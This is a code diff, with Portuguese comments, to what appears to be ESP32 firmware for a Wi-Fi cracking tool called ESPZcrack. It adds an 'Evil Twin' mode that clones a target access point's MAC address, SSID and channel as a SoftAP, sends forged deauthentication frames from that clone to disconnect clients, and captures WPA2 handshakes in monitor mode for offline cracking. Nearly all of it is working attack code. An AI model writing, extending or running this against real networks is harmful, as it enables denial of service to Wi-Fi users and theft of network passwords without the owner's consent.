@@ -62,6 +62,11 @@ static uint32_t capturaDuracaoS = 0;
 static uint32_t ultimoProgresso = 0;
 static uint32_t ligarEm = 0;  // quando ligar o monitor (0 = já ligado); dá tempo do "ok" chegar antes do BT cair
 
+// Método da captura: monitor puro (padrão) ou Evil Twin (sobe um SoftAP clonado do alvo). Nos dois a captura é pelo
+// monitor; o clone muda só a origem do deauth (interface de AP = BSSID) e cria um gêmeo que empurra a estação a cair.
+static bool usarClone = false;
+static wifi_interface_t deauthIf = WIFI_IF_STA;
+
 // Deauth: estações do alvo vistas no monitor (deauth dirigido) e quando foi a última rajada.
 static bool usarDeauth = true;
 static uint8_t estacoes[CRACK_DEAUTH_ESTACOES][6];
@@ -281,15 +286,9 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
   }
 }
 
-static bool monitorLigar(int canal) {
-  // Com Wi-Fi e Bluetooth ligados juntos, o SDK EXIGE o modem sleep (antena única) e o RX fica quase morto (~1 pkt/s):
-  // não dá para pegar o handshake. Então DESLIGAMOS o Bluetooth na captura (blePausar) e aí o Wi-Fi pode ficar em RX
-  // contínuo (WIFI_PS_NONE). O controle cai, mas a captura é resiliente: segue sozinha e guarda o resultado; o BT volta
-  // em monitorDesligar e o app reconecta. Desassocia SEM desligar o rádio (disconnect(true,...) pararia o esp_wifi).
-  blePausar();
-  WiFi.disconnect(false, false);
-  esp_err_t err = esp_wifi_set_ps(WIFI_PS_NONE);
-  if (err == ESP_OK) err = esp_wifi_set_promiscuous(false);
+// Liga o modo promíscuo (monitor) no canal, filtrando só quadros de dados (onde vêm os EAPOL). Comum aos dois métodos.
+static esp_err_t ligarPromiscuo(int canal) {
+  esp_err_t err = esp_wifi_set_promiscuous(false);
   if (err == ESP_OK) {
     wifi_promiscuous_filter_t filtro = {};
     filtro.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA;
@@ -298,6 +297,19 @@ static bool monitorLigar(int canal) {
   if (err == ESP_OK) err = esp_wifi_set_promiscuous_rx_cb(&aoReceber);
   if (err == ESP_OK) err = esp_wifi_set_promiscuous(true);
   if (err == ESP_OK) err = esp_wifi_set_channel(canal, WIFI_SECOND_CHAN_NONE);
+  return err;
+}
+
+static bool monitorLigar(int canal) {
+  // Com Wi-Fi e Bluetooth ligados juntos, o SDK EXIGE o modem sleep (antena única) e o RX fica quase morto (~1 pkt/s):
+  // não dá para pegar o handshake. Então DESLIGAMOS o Bluetooth na captura (blePausar) e aí o Wi-Fi pode ficar em RX
+  // contínuo (WIFI_PS_NONE). O controle cai, mas a captura é resiliente: segue sozinha e guarda o resultado; o BT volta
+  // em monitorDesligar e o app reconecta. Desassocia SEM desligar o rádio (disconnect(true,...) pararia o esp_wifi).
+  blePausar();
+  WiFi.disconnect(false, false);
+  deauthIf = WIFI_IF_STA;  // sem clone, o deauth sai pela interface STA (addr2 forjado = BSSID no próprio quadro)
+  esp_err_t err = esp_wifi_set_ps(WIFI_PS_NONE);
+  if (err == ESP_OK) err = ligarPromiscuo(canal);
   if (err != ESP_OK) {
     registrar("ESPZcrack: falha ao ligar monitor (0x%x)", (unsigned)err);
     return false;
@@ -309,6 +321,49 @@ static void monitorDesligar() {
   esp_wifi_set_promiscuous(false);
   esp_wifi_set_promiscuous_rx_cb(nullptr);
   esp_wifi_set_ps(WIFI_PS_MIN_MODEM);  // volta o modem sleep antes de religar o BT
+  bleRetomar();
+}
+
+// Evil Twin: sobe um SoftAP CLONADO do alvo (mesmo MAC/SSID/canal, WPA2 com senha fictícia) e captura pelo monitor
+// ao mesmo tempo. O gêmeo + as rajadas de deauth (agora pela interface de AP, origem = BSSID real) fazem a estação
+// cair e reassociar na rede REAL; o handshake WPA*02 passa pelo monitor como sempre. Capturamos o handshake da rede
+// real (não do clone), então não há problema de self-TX. **NÃO vence PMF/802.11w** (o deauth continua ignorado).
+static bool cloneLigar(int canal) {
+  blePausar();
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_stop();  // precisa parar para trocar o MAC do AP
+  esp_err_t err = esp_wifi_set_mode(WIFI_MODE_AP);
+  if (err == ESP_OK) err = esp_wifi_set_mac(WIFI_IF_AP, alvoBssid);  // clona o MAC do alvo
+  if (err == ESP_OK) {
+    wifi_config_t ap = {};
+    size_t n = strlen(alvoSsid);
+    memcpy(ap.ap.ssid, alvoSsid, n);
+    ap.ap.ssid_len = n;
+    ap.ap.channel = canal;
+    ap.ap.authmode = WIFI_AUTH_WPA2_PSK;  // clona uma rede WPA2 (senha fictícia; não queremos que associem de fato)
+    strlcpy((char *)ap.ap.password, "espzclone", sizeof ap.ap.password);
+    ap.ap.max_connection = 4;
+    ap.ap.beacon_interval = 100;
+    err = esp_wifi_set_config(WIFI_IF_AP, &ap);
+  }
+  if (err == ESP_OK) err = esp_wifi_start();
+  if (err == ESP_OK) err = esp_wifi_set_ps(WIFI_PS_NONE);
+  deauthIf = WIFI_IF_AP;  // o deauth sai pela interface de AP, cuja MAC é o próprio BSSID clonado
+  if (err == ESP_OK) err = ligarPromiscuo(canal);
+  if (err != ESP_OK) {
+    registrar("ESPZcrack: falha ao subir o clone (0x%x)", (unsigned)err);
+    return false;
+  }
+  return true;
+}
+
+static void cloneDesligar() {
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(nullptr);
+  esp_wifi_stop();
+  esp_wifi_set_mode(WIFI_MODE_STA);  // volta a cliente para a rede de casa reconectar (a MAC da STA não foi tocada)
+  esp_wifi_start();
+  esp_wifi_set_ps(WIFI_PS_MIN_MODEM);
   bleRetomar();
 }
 
@@ -326,7 +381,7 @@ static void enviarDeauth(const uint8_t *destino, uint16_t motivo) {
   q[22] = 0x00; q[23] = 0x00;        // sequência (o rádio preenche)
   q[24] = motivo & 0xFF;             // motivo (little-endian)
   q[25] = (motivo >> 8) & 0xFF;
-  if (esp_wifi_80211_tx(WIFI_IF_STA, q, sizeof q, false) == ESP_OK)
+  if (esp_wifi_80211_tx(deauthIf, q, sizeof q, false) == ESP_OK)
     deauthEnviados.fetch_add(1, std::memory_order_relaxed);
 }
 
@@ -361,10 +416,10 @@ static void progresso() {
 }
 
 static void terminar() {
-  bool monitorAtivo = (fase.load(std::memory_order_acquire) == Fase::CAPTURANDO && ligarEm == 0);
+  bool radioAtivo = (fase.load(std::memory_order_acquire) == Fase::CAPTURANDO && ligarEm == 0);
   ligarEm = 0;
   fase.store(Fase::OCIOSO, std::memory_order_release);
-  if (monitorAtivo) monitorDesligar();
+  if (radioAtivo) { if (usarClone) cloneDesligar(); else monitorDesligar(); }
   redePausar(false);  // a rede volta a cuidar do Wi-Fi de casa
 }
 
@@ -523,6 +578,8 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     strlcpy(alvoSsid, ssid, sizeof alvoSsid);
     alvoCanal = canal;
     usarDeauth = a[3] | true;  // deauth liga por padrão; o app pode mandar false para captura passiva
+    usarClone = !strcmp(a[4] | "monitor", "clone");  // método: "monitor" (padrão) ou "clone" (Evil Twin)
+    if (usarClone) usarDeauth = true;  // o Evil Twin depende do deauth para empurrar a estação
     portENTER_CRITICAL(&crackMux);
     achouPmkid.store(false, std::memory_order_release);
     achouHandshake.store(false, std::memory_order_release);
@@ -546,14 +603,15 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     // app; o monitor liga no próximo cuidarCrack, depois de ligarEm. Aí o BT cai e a captura segue sozinha.
     ligarEm = millis() + 1500;
     fase.store(Fase::CAPTURANDO, std::memory_order_release);
-    registrar("ESPZcrack: alvo %s (canal %d)%s; o Bluetooth vai cair para capturar", ssid, canal,
-              usarDeauth ? " com deauth" : "");
+    registrar("ESPZcrack: alvo %s (canal %d)%s%s; o Bluetooth vai cair para capturar", ssid, canal,
+              usarClone ? " via Evil Twin" : "", usarDeauth && !usarClone ? " com deauth" : "");
     {
       JsonDocument j;
       j["ssid"] = alvoSsid;
       j["canal"] = alvoCanal;
       j["segundos"] = CRACK_CAPTURA_MAX_S;
       j["deauth"] = usarDeauth;
+      j["metodo"] = usarClone ? "clone" : "monitor";
       evento("crack", "capturando", j);
     }
     valor["ok"] = true;
@@ -581,10 +639,10 @@ void cuidarCrack() {
     fase.store(Fase::OCIOSO, std::memory_order_release);
     redePausar(false);
   } else if (f == Fase::CAPTURANDO) {
-    if (ligarEm) {  // hora de ligar o monitor (desliga o BT e começa o RX contínuo), já com o "ok" entregue
+    if (ligarEm) {  // hora de ligar o rádio (desliga o BT e começa o RX contínuo), já com o "ok" entregue
       if ((int32_t)(millis() - ligarEm) < 0) return;
       ligarEm = 0;
-      if (!monitorLigar(alvoCanal)) {
+      if (!(usarClone ? cloneLigar(alvoCanal) : monitorLigar(alvoCanal))) {
         terminar();
         return;
       }
